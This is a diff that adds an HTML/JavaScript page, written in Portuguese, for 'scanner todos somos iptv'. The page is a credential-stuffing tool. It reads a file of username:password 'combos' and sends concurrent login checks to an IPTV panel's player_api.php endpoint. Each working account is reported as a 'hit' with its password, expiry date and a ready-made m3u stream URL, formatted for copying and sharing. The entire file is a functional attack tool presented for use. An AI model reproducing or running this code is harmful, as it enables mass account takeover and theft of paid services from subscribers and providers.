@@ -1,0 +1,320 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>scanner todos somos iptv</title>
+<style>
+  body {
+    background: #121212;
+    color: #00ffcc;
+    font-family: 'Courier New', Courier, monospace;
+    padding: 20px;
+    margin: 0;
+    display: flex;
+    flex-direction: column;
+    min-height: 100vh;
+  }
+  h1 {
+    text-align: center;
+    margin-bottom: 20px;
+    text-shadow: 0 0 10px #00ffcc;
+    font-weight: 900;
+    font-size: 2.5em;
+  }
+  label {
+    font-weight: bold;
+    display: block;
+    margin-top: 10px;
+  }
+  input[type=text], input[type=file], select {
+    width: 100%;
+    padding: 10px;
+    margin-top: 6px;
+    background: #222;
+    border: none;
+    color: #00ffcc;
+    font-size: 16px;
+    border-radius: 5px;
+    box-sizing: border-box;
+  }
+  button {
+    margin-top: 15px;
+    padding: 14px 20px;
+    font-size: 20px;
+    background: #00ffcc;
+    color: #121212;
+    border: none;
+    border-radius: 8px;
+    cursor: pointer;
+    transition: background 0.3s ease;
+    width: 100%;
+    font-weight: 700;
+  }
+  button:disabled {
+    background: #006655;
+    cursor: not-allowed;
+  }
+  button:hover:not(:disabled) {
+    background: #33ffdd;
+  }
+  #status {
+    margin-top: 20px;
+    font-size: 18px;
+    text-align: center;
+    font-weight: 700;
+  }
+  #hits {
+    margin-top: 20px;
+    flex-grow: 1;
+    max-height: 50vh;
+    overflow-y: auto;
+    scrollbar-width: thin;
+    scrollbar-color: #00ffcc transparent;
+  }
+  #hits::-webkit-scrollbar {
+    width: 8px;
+  }
+  #hits::-webkit-scrollbar-thumb {
+    background-color: #00ffcc;
+    border-radius: 4px;
+  }
+  .hit-card {
+    background: #004d40;
+    border: 1.5px solid #00ffcc;
+    border-radius: 10px;
+    padding: 18px 18px 50px 18px;
+    margin-bottom: 14px;
+    box-shadow: 0 0 12px #00ffccaa;
+    line-height: 1.6em;
+    font-size: 16px;
+    position: relative;
+    word-break: break-word;
+  }
+  .hit-title {
+    font-size: 1.3em;
+    font-weight: 900;
+    color: #ffff33;
+    margin-bottom: 10px;
+    text-shadow: 0 0 4px #ffff33;
+  }
+  .copy-btn {
+    position: absolute;
+    bottom: 12px;
+    right: 12px;
+    background: #00ffcc;
+    color: #121212;
+    border: none;
+    border-radius: 6px;
+    padding: 6px 10px;
+    font-weight: 700;
+    font-size: 14px;
+    cursor: pointer;
+    transition: background 0.3s ease;
+  }
+  #copyAllBtn {
+    background: #ffcc00;
+    color: #121212;
+    margin-top: 20px;
+    font-size: 18px;
+    font-weight: bold;
+  }
+</style>
+</head>
+<body>
+<h1>scanner todos somos iptv</h1>
+
+<label for="panel">Painel IPTV (ex: painel.com:8080 ou http://painel.com)</label>
+<input type="text" id="panel" placeholder="Digite o painel aqui" autocomplete="off" />
+
+<label for="file">Arquivo combos (.txt, user:pass por linha)</label>
+<input type="file" id="file" accept=".txt" />
+
+<label for="speed">Quantidade de Bots (Velocidade de Varredura)</label>
+<select id="speed">
+  <option value="5">Lento (5)</option>
+  <option value="10" selected>Médio (10)</option>
+  <option value="20">Rápido (20)</option>
+  <option value="30">Insano (30)</option>
+</select>
+
+<button id="startBtn" disabled>Iniciar Scan</button>
+<button id="stopBtn" disabled>Parar Scan</button>
+
+<div id="status">Status: parado | Hits: 0 | Falhas: 0</div>
+
+<button id="copyAllBtn" style="display:none;">📋 Copiar Todos os Hits</button>
+<div id="hits"></div>
+
+<script>
+(() => {
+  const panelInput = document.getElementById('panel');
+  const fileInput = document.getElementById('file');
+  const speedInput = document.getElementById('speed');
+  const startBtn = document.getElementById('startBtn');
+  const stopBtn = document.getElementById('stopBtn');
+  const statusDiv = document.getElementById('status');
+  const hitsDiv = document.getElementById('hits');
+  const copyAllBtn = document.getElementById('copyAllBtn');
+
+  let combos = [];
+  let running = false;
+  let hits = [];
+  let fails = 0;
+  let currentIndex = 0;
+  let concurrency = 10;
+
+  function sanitizePanel(input) {
+    input = input.trim();
+    return input.replace(/^https?:\/\//, '');
+  }
+
+  function checkStart() {
+    startBtn.disabled = !(panelInput.value.trim() && combos.length > 0) || running;
+  }
+
+  fileInput.addEventListener('change', e => {
+    const file = e.target.files[0];
+    if (!file) {
+      combos = [];
+      checkStart();
+      return;
+    }
+    const reader = new FileReader();
+    reader.onload = () => {
+      combos = reader.result.split(/\r?\n/).filter(l => l.includes(':'));
+      checkStart();
+    };
+    reader.readAsText(file);
+  });
+
+  panelInput.addEventListener('input', checkStart);
+  speedInput.addEventListener('change', () => concurrency = parseInt(speedInput.value));
+
+  startBtn.addEventListener('click', () => {
+    if (running) return;
+    running = true;
+    currentIndex = 0;
+    hits = [];
+    fails = 0;
+    hitsDiv.innerHTML = '';
+    statusDiv.textContent = 'Status: iniciando scan | Hits: 0 | Falhas: 0';
+    startBtn.disabled = true;
+    stopBtn.disabled = false;
+    copyAllBtn.style.display = 'none';
+    concurrency = parseInt(speedInput.value);
+    scanNext();
+  });
+
+  stopBtn.addEventListener('click', () => {
+    running = false;
+    statusDiv.textContent = `Status: parado | Hits: ${hits.length} | Falhas: ${fails}`;
+    startBtn.disabled = false;
+    stopBtn.disabled = true;
+  });
+
+  copyAllBtn.addEventListener('click', async () => {
+    if (!hits.length) return;
+    const texto = hits.map(hit => 
+`🌑 Servidor: http://${hit.painel}
+🔄 Porta: 80
+👨🏻‍💻 Usuário: ${hit.usuario}
+👁️‍🗨️ Senha: ${hit.senha}
+📆 Expira: ${hit.exp || 'Ilimitado'}
+🎯 Conexões: ${hit.active_cons || '?'}
+㊝ m3u_url: ${hit.m3u}\n`
+    ).join('\n');
+
+    try {
+      await navigator.clipboard.writeText(texto);
+      alert("Todos os hits foram copiados com sucesso!");
+    } catch (err) {
+      alert("Erro ao copiar. Se estiver no celular, mantenha pressionado e selecione copiar manualmente.");
+    }
+  });
+
+  function addHit(hit) {
+    hits.push(hit);
+    const card = document.createElement('div');
+    card.className = 'hit-card';
+    const texto = `🌑 Servidor: http://${hit.painel}
+🔄 Porta: 80
+👨🏻‍💻 Usuário: ${hit.usuario}
+👁️‍🗨️ Senha: ${hit.senha}
+📆 Expira: ${hit.exp || 'Ilimitado'}
+🎯 Conexões: ${hit.active_cons || '?'}
+㊝ m3u_url: ${hit.m3u}`;
+
+    card.innerHTML = `
+      <div class="hit-title">✅ H!T ENCONTRADO</div>
+      ${texto.replace(/\n/g, '<br>')}
+      <br><br>
+      <button class="copy-btn">Copiar</button>
+    `;
+
+    card.querySelector('.copy-btn').addEventListener('click', async () => {
+      try {
+        await navigator.clipboard.writeText(texto);
+        alert('HIT copiado para a área de transferência!');
+      } catch {
+        alert("Erro ao copiar. Em celulares, pressione e segure para copiar manualmente.");
+      }
+    });
+
+    hitsDiv.appendChild(card);
+    updateStatus();
+    copyAllBtn.style.display = 'block';
+  }
+
+  async function checkCombo(panel, usuario, senha) {
+    try {
+      const url = `http://${panel}/player_api.php?username=${encodeURIComponent(usuario)}&password=${encodeURIComponent(senha)}&type=m3u`;
+      const response = await fetch(url);
+      if (!response.ok) throw new Error();
+      const text = await response.text();
+      if (!text.includes('username')) throw new Error();
+      const data = JSON.parse(text);
+      if (data.user_info?.status === 'Active') {
+        const expDate = data.user_info.exp_date ? new Date(data.user_info.exp_date * 1000).toLocaleString('pt-BR') : 'Ilimitado';
+        addHit({
+          usuario,
+          senha,
+          painel: panel,
+          exp: expDate,
+          active_cons: data.user_info.active_cons,
+          m3u: `http://${panel}/get.php?username=${usuario}&password=${senha}&type=m3u_plus`
+        });
+      } else throw new Error();
+    } catch {
+      fails++;
+      updateStatus();
+    }
+  }
+
+  function updateStatus() {
+    statusDiv.textContent = `Status: escaneando | Hits: ${hits.length} | Falhas: ${fails}`;
+  }
+
+  async function scanNext() {
+    if (!running) return;
+    const toScan = combos.slice(currentIndex, currentIndex + concurrency);
+    if (toScan.length === 0) {
+      running = false;
+      statusDiv.textContent = `Status: finalizado | Hits: ${hits.length} | Falhas: ${fails}`;
+      startBtn.disabled = false;
+      stopBtn.disabled = true;
+      return;
+    }
+    currentIndex += concurrency;
+    await Promise.all(toScan.map(async line => {
+      if (!running || !line.includes(':')) return;
+      const [usuario, senha] = line.split(':');
+      const panelSanitized = sanitizePanel(panelInput.value);
+      await checkCombo(panelSanitized, usuario.trim(), senha.trim());
+    }));
+    setTimeout(scanNext, 10);
+  }
+})();
+</script>
+</body>
+</html>
